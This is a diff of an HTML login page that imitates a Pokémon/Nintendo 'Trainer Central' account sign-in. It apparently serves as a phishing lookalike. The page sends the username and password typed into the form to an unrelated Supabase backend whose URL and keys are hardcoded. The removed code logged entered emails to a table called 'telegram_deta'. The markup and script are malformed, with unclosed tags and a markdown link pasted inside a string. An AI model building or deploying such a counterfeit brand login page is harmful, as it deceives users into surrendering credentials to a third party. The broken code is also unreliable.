@@ -177,11 +177,11 @@
 
     <h1>Log in to your Pokémon Trainer Central account</h1>
 
-    <form onsubmit="return handleLogin(event)">
-        
+    <form>
         <div class="input-group">
             <input type="text" class="input-text" placeholder="Username" required>
         </div>
+
         <div class="input-group">
             <input type="password" class="input-password" placeholder="Password" required>
         </div>
@@ -214,24 +214,25 @@
 
     <a href="#" class="create-account-btn">Create an Account</a>
 
-    <div class="footer"
-        const supabaseUrl = 'https://tiirrdzubbgujimnfvpq.supabase.co';
-const supabaseAnonKey =sb_publishable_ZUGJgeRzYNWiBAMr4hD1yw_LJcJdy-1
-const supabase = supabase.createClient(supabaseUrl, supabaseAnonKey);
+    <div class="footer">
         &copy; 2026 Pokémon.<br>
-    async function handleLogin(event) { event.preventDefault(); }
         &copy; 1995 - 2026 Nintendo/Creatures Inc./GAME FREAK inc. TM, &reg; Nintendo.
-  const { data, error } = await supabase
-    .from('telegram_deta')
-    .insert([{ email: email, login_time: new Date().toISOString() }]);
+    </div>
+  <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+<script
+  const supabaseUrl = 'https://tiirrdzubbgujimnfvpq.supabase.co](https://tiirrdzubbgujimnfvpq.supabase.co)';
+  const supabaseAnonKey =sb_publishable_FC02lttiYxYauUjhb7goTw_skDXVZkR
+  const supabase = supabase.createClient(supabaseUrl, supabaseAnonKey);
 
-  if (error) {
-    console.error('Error inserting data:', error);
-  } else {
-        alert('Function triggered');
-    console.log('Data saved:', data);
+  async function handleLogin(email, password) {
+    const { error } = await supabase.auth.signInWithPassword({
+      email: email,
+      password: password,
+    });
+    if (error) alert(error.message);
+    else alert('लॉग इन सफल रहा!');
   }
-}
-    
+</script>
+
 </body>
 </html>
